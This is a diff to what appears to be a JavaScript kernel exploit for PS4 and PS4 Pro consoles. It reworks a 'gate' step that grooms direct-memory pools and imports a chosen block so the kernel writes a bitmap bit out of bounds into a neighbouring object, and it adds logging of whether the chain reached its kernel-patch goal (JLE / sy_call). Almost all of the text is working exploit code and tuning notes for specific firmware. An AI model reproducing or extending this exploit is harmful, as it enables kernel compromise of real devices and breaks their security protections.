@@ -570,31 +570,37 @@
       if (J >= GRUNS[_gi].lo && J <= GRUNS[_gi].hi) return true;
     return false;
   }
-  // ===== THE GATE NO LONGER NEEDS A FREE DMEM BLOCK (655 DESCRIPTOR FORM) =
-  // The old gate imported ONE real block Jgate = (0x17BF+q)*64 + b into A.
-  // That needs Jgate to be a FREE dmem block, and a PS4 Pro boot map has none
-  // in 0x60000..0x60FFF for q 0x4C..0x7F (its gate region only holds
-  // 0x60000+704 -> q 0x41..0x4B) while its low blocks 0x1040..0x12FF are
-  // occupied. So the gate bit is planted by 826289E0 (655) from a forged
-  // descriptor instead:
-  //     desc = 0x10000000 | ((0x17BF+q) << 6) | ((Z+1)&63)    (bit 23 clear)
-  // 826289E0 sets bit b at pool+0x8278+idx*8, so with the descriptor fed to
-  // 655 on A that address is A+0x8278+(0x17BF+q)*8 = V+0x70+q*8 -- EXACTLY
-  // the bit the gate import planted (V's bitmap-A leaf qword q, bit bo+1).
-  // It needs no free block at all, so q is the full structural window
-  // 0x41..0x7F (q>>6 == 1 and idxA>>6 == 0x60 both hold for every q there).
+  // ===== THE GATE: AN IMPORT INTO A (see GATE-IMPORT / PAIR below) =======
+  // Historical note. The very first gate imported ONE free block
+  // Jg = idxA*64 + ((Z+1)&63) (leaf q, bit (Z+1)&63) into A. The kernel then
+  // wrote that block's bitmap bit at A+0x8278+idxA*8 -- OOB by 0x278 bytes,
+  // exactly V+0x70+q*8 (V's bitmap-A leaf qword q, bit bo+1): the forged
+  // block Z+1 that V's 654 consumes when ORD0 sits BELOW q. On the base
+  // console 0x60000..0x602BF is free and this worked (gate leaves 8/8).
+  // A PS4 Pro boot has no free block there for q=0x6B, and its ORD0 sits
+  // ABOVE q, so V's 654 maps only V's own ORD0 blocks and the forged bit is
+  // not needed at all (lanes are matched against ORD0 blocks as well).
+  // The 655-descriptor form that replaced the import (write a forged
+  // descriptor at Ava, call 655 on A) made the Pro show the system dialog
+  // "There is not enough free system memory." at AA14-GATE655 (build
+  // fw1404-1e07113eddac) -- it is NOT used any more.
+  // Now each pair first imports one free block from the measured runs into A
+  // (GATE-IMPORT, in-bounds: the bit lands in A's own bitmap B and A's
+  // freeB += 1), V is imported/mapped, and the lane check decides. On a
+  // later pair a boot with a free Jgate tries the OLD gate import instead,
+  // which is the one that lands the bit in V's bitmap-A leaf qword q.
   var Q_LO = 0x41, Q_HI = 0x7F;
   var _grTxt = [];
   for (var _gri = 0; _gri < GRUNS.length; _gri++)
     _grTxt.push(h32(GRUNS[_gri].lo) + "+" + GRUNS[_gri].n);
   r.E_gate_region = GRUNS.length
     ? { measured: true, n_runs: GRUNS.length, runs: _grTxt, ioctls: _gguard,
-        Q_LO: h32(Q_LO), Q_HI: h32(Q_HI), gate_mode: "655",
-        note: "gate region only reported now: the gate is a 655 descriptor write, no free block needed" }
-    : { measured: false, why: "no free run at pa hi 0x26..0x50 (not needed by the 655 gate)",
-        ioctls: _gguard, gate_mode: "655" };
-  CK("GATE-REGION", "655 gate: no free block needed, q window " + h32(Q_LO) + ".." + h32(Q_HI)
-     + "; gate region runs [" + _grTxt.join(" ") + "]");
+        Q_LO: h32(Q_LO), Q_HI: h32(Q_HI), gate_mode: "import",
+        note: "reported only: the gate needs no block from this region (an in-bounds import from the free runs is used first)" }
+    : { measured: false, why: "no free run at pa hi 0x26..0x50 (not needed by the gate)",
+        ioctls: _gguard, gate_mode: "import" };
+  CK("GATE-REGION", "q window " + h32(Q_LO) + ".." + h32(Q_HI)
+     + "; gate region runs [" + _grTxt.join(" ") + "] (reported only)");
   var NP = 1, IDX_CEIL = 0x17BF + Q_HI, IDX_FLOOR = 0x17BF + Q_LO;
   var q = -1, Z = -1, ORD0 = -1;
   var NEED = -1, NORD = -1, NFORGE_PLAN = -1, NDESC_PLAN = -1;
@@ -815,14 +821,13 @@
   // window and only q = 0x53 has free prime blocks this boot (q = 0x40 would
   // put idxA>>6 at 0x5F and move the gate's lvl1 write off A+0x10578).
   // Every alternative keeps f3_qword, f5_prime_hi and the no-overlap rule.
-  // ===== THE GATE, 655 DESCRIPTOR FORM (see GATE-REGION above) ==========
-  // A is imported and 654-mapped before the gate, and its descriptor array
-  // page is aliased at Ava. ONE forged descriptor written there and a 655 on
-  // A's mapping make 826289E0 set bit (Z+1)&63 of the qword at
-  // A+0x8278+(0x17BF+q)*8 = V+0x70+q*8 -- the same bit the old gate import
-  // planted, with no free DMEM block required.
-  var GATE_DESC = 0;
-  r.E_gate_search = { mode: "655", base: null, chosen: null };
+  // ===== THE GATE BLOCK IS PART OF THE PLAN, NOT AN AFTERTHOUGHT ==========
+  // The original gate import needs ONE real block of its own, at
+  //     Jg = idxA*64 + ((Z+1) & 63)   =   idxA*64 + bo + 1
+  // (leaf q, bit bo+1 = the forged block Z+1). It is planned here and
+  // checked live on the pair that uses it (PR[i].Hgate_free).
+  var GATE_DESC = 0;     // kept for the result shape only -- no 655 is sent
+  r.E_gate_search = { mode: "import", base: null, chosen: null };
   if (Z >= 0) {
     var _idxG = idxA, _bitG = (Z + 1) & 63;
     GATE_DESC = (0x10000000 | (_idxG << 6) | _bitG) >>> 0;
@@ -830,13 +835,8 @@
       idx_gate: h32(_idxG), bit_gate: _bitG, desc: h32(GATE_DESC),
       lands: "A+0x" + (0x8278 + _idxG * 8).toString(16)
              + " = V+0x" + (0x8278 + _idxG * 8 - 0x14000).toString(16) };
-    if ((GATE_DESC & 0x30000000) !== 0x10000000 || (GATE_DESC & 0x800000) !== 0) {
-      r.E_gate_search.verdict = "gate descriptor failed its state / bit-23 check";
-      q = -1; Z = -1; ORD0 = -1; idxA = -1;
-    } else {
-      r.E_gate_search.chosen = { mode: "655", desc: h32(GATE_DESC),
-        idx_gate: h32(_idxG), bit_gate: _bitG };
-    }
+    r.E_gate_search.chosen = { mode: "import", Jgate: h32(_idxG * 64 + _bitG),
+      want_bit: "V+0x" + (0x70 + q * 8).toString(16) + " bit " + _bitG };
   }
 
   // the triple probe descriptor
@@ -858,9 +858,10 @@
       Jgate_old: h32(Jg), Hgate_old: hx(paOf(Jg).hi, paOf(Jg).lo),
       _Jgate_old: Jg, gate_desc: h32(GATE_DESC),
       _kb: kb, _Vprime: Z + 9 + pi0, _b0: b0, expect_array: ex,
-      Hgate_free: true });
+      // the old gate import's block: free on the base console's gate region
+      Hgate_free: inGate(Jg) });
   }
-  var gFree = PR.length;      // 655 gate: every pair is gateable without a free block
+  var gFree = PR.length;      // import gate: gateable without a free gate-region block
 
   // DERIVED, NOT HARDCODED: W's VA reservation must cover the sweep's len.
   // Fire AA died exactly here. mp(Wfd, 0x1000000) was written when NSWEEP was
@@ -1370,7 +1371,7 @@
 
     for (var ii = 0; ii < NP && WIN === null && !out.HALTED; ii++) {
       var P = PR[ii], row = { pair: P.pair, close_order: P.close_order,
-                              M1: P.M1, gate_desc: P.gate_desc, expect_array: P.expect_array };
+                              M1: P.M1, expect_array: P.expect_array };
       CK("PAIR", "pair " + P.pair + " " + P.close_order + " begins");
       row.groom = "shared run of " + gpool.length + " pools, NONE closed "
                 + "-- A/V/W come from fresh ascending slab space";
@@ -1435,52 +1436,121 @@
         rows.push(row); continue; }
       CK("A-READY", "pair " + P.pair + " marker " + row.A.marker + " at Ava+0x400");
 
-      // ---- THE GATE: IN-BOUNDS IMPORT (no OOB write, no 655 syscall) -----
-      // History. The original gate imported a free block Jgate = idxA*64+b
-      // into A; the kernel then wrote that block's bitmap bit OOB at
-      // A+0x8278+idxA*8 = V+0x70+q*8 (V's bitmap-A leaf qword q). On a PS4
-      // Pro no such block is free for q=0x6B (the gate region there is only
-      // 0x60000..0x602BF). The 655-descriptor gate that replaced it (write a
-      // forged descriptor at Ava and call 655 on A) made the console show its
-      // system dialog "There is not enough free system memory." RIGHT AT that
-      // call: the persisted checkpoint log of build fw1404-1e07113eddac
-      // stops at AA14-GATE655 and nothing after it arrived. And the base
-      // console ran its whole chain with the gate bit never consumed by V's
-      // 654 (ORD0 blocks sit BELOW q there), so the gate bit is not needed
-      // for V's 654 to map V's own blocks.
-      // The gate is therefore a plain IN-BOUNDS import of ONE free block from
-      // a measured run into A: the kernel writes its bitmap bit inside A's
-      // own bitmap B (A+0x8278+(blk>>6)*8, inside A's 0x10480 object) and
-      // moves A's freeB by one -- the same counter change the old gate import
-      // made -- with no OOB write and no 655 call at all.
-      var gateBlk = -1;
-      for (var gb2 = 0; gb2 < RUNS.length && gateBlk < 0; gb2++) {
-        var gCand = [RUNS[gb2].lo, RUNS[gb2].lo + RUNS[gb2].n - 1];
-        for (var gc2 = 0; gc2 < gCand.length; gc2++) {
-          var gB = gCand[gc2];
-          if (gB < 0) continue;
-          if (gB >= Z && gB < Z + 12) continue;           // the prime window
-          if (gB >= ORD0 && gB < ORD0 + NEED) continue;    // V's ORD0 import
-          gateBlk = gB; break;
-        }
+      // ---- THE GATE: AN IMPORT INTO A (no 655 syscall) -------------------
+      // Each pair spends one import into A:
+      //   * "old": Jgate = idxA*64 + ((Z+1)&63) -- the original gate. It is a
+      //     block of leaf q, bit (Z+1)&63; the kernel writes its bit OOB at
+      //     A+0x8278+idxA*8 = V+0x70+q*8 (V's bitmap-A leaf qword q) -- the
+      //     forged block Z+1 that V's 654 then consumes (forged_seen). Only
+      //     possible when that block is free (base console: gate region
+      //     0x60000..0x602BF free). A Pro boot has it occupied.
+      //   * "in-bounds": any free block of the measured runs, its bit inside
+      //     A's own bitmap B (A+0x8278+(blk>>6)*8) and A's freeB += 1. No OOB
+      //     write, nothing outside A's 0x10480 object. The Pro boot sits in
+      //     A's own bitmap B; V's 654 then maps only V's own ORD0 blocks
+      //     (ORD0 sits above q there) and the lane check accepts them.
+      // The 655-descriptor form is gone: it made the Pro show the system
+      // dialog "There is not enough free system memory." (AA14-GATE655,
+      // build fw1404-1e07113eddac).
+      // The old gate's block is tried FIRST -- on the boot it was built for
+      // (the base console) it reproduces the hardware-proven 8/8 gate; on a
+      // Pro boot the block is occupied (inGate false), so the pair goes
+      // straight to the in-bounds import. NP is 1: no second pair follows.
+      /* gate tag -> import block. `old` first when that block is free, else
+         in-bounds; see the note above. */
+      var gateBlk = -1, gateTag = null;
+      var jgFree = P.Hgate_free && P._Jgate_old > 0;
+      if (jgFree) { gateBlk = P._Jgate_old; gateTag = "old"; }
+      else {
+        for (var gb2 = 0; gb2 < RUNS.length && gateBlk < 0; gb2++)
+          for (var gc2 = 0; gc2 < RUNS[gb2].n && gateBlk < 0; gc2++) {
+            var gB = RUNS[gb2].lo + gc2;
+            if (gB < 0) continue;
+            if (gB >= Z && gB < Z + 12) continue;         // the prime window
+            if (gB >= ORD0 && gB < ORD0 + NEED) continue;  // V's ORD0 import
+            /* never a block whose bit would land on a prime leaf (V's
+               bitmap-A leaf qword for Z+9+p, bit (Z+9+p)&63): the prime is
+               V's only real block on the Pro order, a consumed prime bit
+               would make V's 654 map the forged block Z+1 instead */
+            var _gO = 0x8278 + ((gB >>> 6) << 3), badG = false;
+            for (var _px = 0; _px < NP; _px++)
+              if (_gO === 0x8278 + ((Z + 9 + _px) >>> 6) * 8 && (gB & 63) === ((Z + 9 + _px) & 63)) badG = true;
+            if (badG) continue;
+            gateBlk = gB; gateTag = "in-bounds"; break;
+          }
       }
+      row.gate_tag = gateTag;
       row.gate_blk = gateBlk < 0 ? null : h32(gateBlk);
       row.gate_addr = gateBlk < 0 ? null
         : ("A+0x" + (0x8278 + (gateBlk >>> 6) * 8).toString(16));
-      CK("GATE-INBOUNDS", "pair " + P.pair + " import free block "
-         + (gateBlk < 0 ? "NONE" : h32(gateBlk)) + " into A -> bit at "
-         + row.gate_addr + " (in-bounds, no OOB, no 655)");
-      if (gateBlk < 0) { row.SKIP = "no free block for an in-bounds gate";
+      if (gateBlk < 0) { row.SKIP = "no free block for a gate import";
         CK("PAIR-SKIP", "pair " + P.pair + " " + row.SKIP); rows.push(row); continue; }
+      /* Observed state of the qword the bit lands in, BEFORE the import.  A's
+         654 mapping at Ava is A+0 for the first 0x20000, so it is read there
+         only when it is below 0x20000: 0x8278+(blk>>6)*8-0x14000 is negative
+         (A's own bitmap B, A+0x8280 for 0x43) for the small Pro blocks and
+         positive for the base console (Jgate 0x60400 -> V+0x4038).  The
+         address in V is reported either way. */
+      var _gb64 = (gateBlk >>> 6), _gOff = 0x8278 + _gb64 * 8;
+      function gateWhere(off, blk) {
+        var o = { off: "A+0x" + off.toString(16),
+          voff: "V" + (off - 0x14000 < 0 ? "-0x" : "+0x")
+                + Math.abs(off - 0x14000).toString(16),
+          dest: (off - 0x14000) < 0 ? "A's own bitmap B" : "V+0x" + (off - 0x14000).toString(16),
+          onPrimeLeaf: false, onGateLeaf: false, q: null, qhi: null, bit: null };
+        for (var _pq = 0; _pq < NP; _pq++) {
+          if (off === 0x8278 + ((Z + 9 + _pq) >>> 6) * 8 && (blk & 63) === ((Z + 9 + _pq) & 63))
+            o.onPrimeLeaf = true;
+          if ((off - 0x14000) === 0x70 + q * 8 && (blk & 63) === ((Z + 1 + _pq) & 63))
+            o.onGateLeaf = true;
+        }
+        if (off < 0x40000) {
+          o.q = h32(p.read4(am.va.add32(off)) >>> 0);
+          o.qhi = h32(p.read4(am.va.add32(off + 4)) >>> 0);
+          var w = (((blk & 63) >= 32) ? (p.read4(am.va.add32(off + 4)) >>> 0)
+                                      : (p.read4(am.va.add32(off)) >>> 0));
+          o.bit = (((w >>> ((blk & 63) & 31)) & 1) === 1);
+        }
+        return o;
+      }
+      var GW = gateWhere(_gOff, gateBlk);
+      row.gate_off = +_gOff; row.gate_voff = GW.voff; row.gate_dst = GW.dest;
+      row.gate_on_prime_leaf = GW.onPrimeLeaf; row.gate_on_gate_leaf = GW.onGateLeaf;
+      row.gate_q_before = GW.q; row.gate_qhi_before = GW.qhi; row.gate_bit_before = GW.bit;
+      row.A_cnt_before_gate = cnt(Afd);
+      CK("GATE-IMPORT", "pair " + P.pair + " gate=" + gateTag + " import block "
+         + h32(gateBlk) + (gateTag === "old" ? " (OOB bit)" : "") + " into A -> bit at "
+         + GW.off + " = " + GW.dest + " (" + GW.voff + ") prime_leaf=" + GW.onPrimeLeaf
+         + " gate_leaf=" + GW.onGateLeaf + " before " + GW.q + "," + GW.qhi
+         + " bit=" + GW.bit + " A " + row.A_cnt_before_gate);
       row.gate_oob = imp(Afd, gateBlk, 1);
       row.A_cnt_after_gate = cnt(Afd);
       row.gate_after = h32(p.read4(am.va) >>> 0);
-      if (row.gate_oob.rc !== 0) { row.SKIP = "gate import failed";
+      p.read4(am.va.add32(0x800));
+      var GW2 = gateWhere(_gOff, gateBlk);
+      row.gate_q_after = GW2.q; row.gate_qhi_after = GW2.qhi; row.gate_bit_after = GW2.bit;
+      /* true when the aimed bit is SET afterwards and was clear before (== is
+         not ===: h32() returns strings, the snapshot bit is a boolean) */
+      row.gate_bit_set = (GW2.bit == true) && !(GW.bit == true);
+      if (row.gate_oob.rc !== 0) {
+        CK("GATE-FAIL", "pair " + P.pair + " gate=" + gateTag + " import of block "
+           + h32(gateBlk) + " rc " + row.gate_oob.rc + " errno " + row.gate_oob.errno
+           + " A " + row.A_cnt_before_gate + " -> " + row.A_cnt_after_gate);
+        /* pair 1 only: the planned old-gate block was occupied (the map is a
+           snapshot); one pair is all that is lost, the next pair plans again
+           from the updated runs and falls back to the in-bounds import */
+        if (gateTag === "old") {
+          row.SKIP = "old gate block not free on this boot (rc " + row.gate_oob.rc + " errno " + row.gate_oob.errno + ")";
+          rows.push(row); continue;
+        }
+        row.SKIP = "gate import failed";
         CK("PAIR-SKIP", "pair " + P.pair + " gate import rc " + row.gate_oob.rc
            + " errno " + row.gate_oob.errno);
         rows.push(row); continue; }
-      CK("GATE-DONE", "pair " + P.pair + " in-bounds gate import ok, A "
-         + row.A_cnt_after_gate);
+      CK("GATE-DONE", "pair " + P.pair + " gate=" + gateTag + " import ok, A "
+         + row.A_cnt_before_gate + " -> " + row.A_cnt_after_gate
+         + ", qword " + GW.q + "," + GW.qhi + " -> " + GW2.q + "," + GW2.qhi
+         + " bit " + GW.bit + " -> " + GW2.bit + " (gate_leaf=" + GW.onGateLeaf + ")");
 
       row.V = {};
       row.V.imp = imp(Vfd, P._b0, NORD); row.V.c1 = cnt(Vfd);
@@ -1538,8 +1608,19 @@
       for (var hk = 0; hk < 8; hk++) if (hits[hk]) hl.push(hk);
       row.lanes_matched = hl; row.lane_count = nhit; row.forged_seen = forgedSeen;
       row.GATE = (row.V.map654 === 0) && (nhit > 0);
+      /* the first eight dwords of the final snapshot -- the actual V
+         0x1f00xxxx array -- so a failed pair is diagnosable from the answer */
+      row.lanes_final = snaps.length ? snaps[snaps.length - 1].dwords.slice(0, 8) : [];
+      row.snap_count = snaps.length;
+      if (!row.GATE) {
+        if (row.V.map654 !== 0) row.why = "V 654 rc " + row.V.map654 + " errno " + row.V.errno654;
+        else if (row.gate_oob.rc !== 0) row.why = "gate import failed";
+        else if (!row.gate_bit_set) row.why = "gate import rc 0 but no bit changed at " + row.gate_dst + " (last " + row.gate_q_after + "," + row.gate_qhi_after + ")";
+        else row.why = "V 654 ok but no V-owned block in the 8 lanes (V " + row.V.c2 + " -> " + row.V.c3 + ", gate " + row.gate_tag + " bit at " + row.gate_dst + ")";
+      }
       CK("GATE-VERDICT", "pair " + P.pair + " lanes " + (hl.length ? hl.join("/") : "none")
-         + " forged_seen=" + forgedSeen + " GATE=" + row.GATE);
+         + " forged_seen=" + forgedSeen + " GATE=" + row.GATE
+         + (row.GATE ? "" : " why: " + row.why + " lanes0 " + row.lanes_final.slice(0, 4).join(" ")));
       rows.push(row);
       if (row.GATE) WIN = { i: ii, Afd: Afd, Vfd: Vfd, Wfd: Wfd,
                             Ava: am.va, Vva: vm.va };
@@ -3987,6 +4068,24 @@
   srRun(srLeft, "post-teardown");
 
   r.Z = out; r.Z_teardown = td;
+  /* The host gates step 2 on JLE / sy_call (present only after the kernel
+     patch).  When the stage ends WITHOUT them, say so in the answer itself,
+     in one line, so the STOP screen does not hide it behind a JSON dump. */
+  var kxOk = false;
+  try { kxOk = !!(out.RAref && out.RAref.KXW && out.RAref.KXW.ok); } catch (kxE0) {}
+  if (!kxOk) {
+    var zf = out.F_GATE ? "gate passed on pair " + out.F_GATE.pair
+      : ("gate FAILED" + (out.F_pairs && out.F_pairs.length
+          ? " (" + out.F_pairs.length + " pair(s) tried; last: " + (out.F_pairs[out.F_pairs.length - 1].SKIP || out.F_pairs[out.F_pairs.length - 1].why) + ")"
+          : "")),
+        tp = out.G_triple ? ("triple " + out.G_triple.TRIPLE) : ((out.F_GATE && out.F_GATE.fds) ? "triple not reached" : "triple n/a"),
+        nx = out.EXC ? ("exception " + out.EXC)
+           : out.HALTED ? ("halted " + out.HALTED)
+           : out.F_GATE ? (out.G_triple && out.G_triple.TRIPLE ? "no kernel patch in the answer (kernel hunt did not pass its checks)" : "triple probe failed: W is not at V+0x14000")
+           : "no kernel patch in the answer";
+    r.F_NOTPATCHED = "NOT-PATCHED: stage 01 ended without JLE/sy_call -- " + zf + ", " + tp + ", " + nx
+      + "; pools kept open " + (td.kept ? td.kept.length : 0) + ", safe-exit " + sr.VERDICT;
+  }
   CK("END", "fire BH complete, GATE=" + (out.F_GATE ? "pass" : "none")
      + " TRIPLE=" + (out.G_triple ? out.G_triple.TRIPLE : "n/a")
      + " SAFE-RELEASE=" + sr.VERDICT
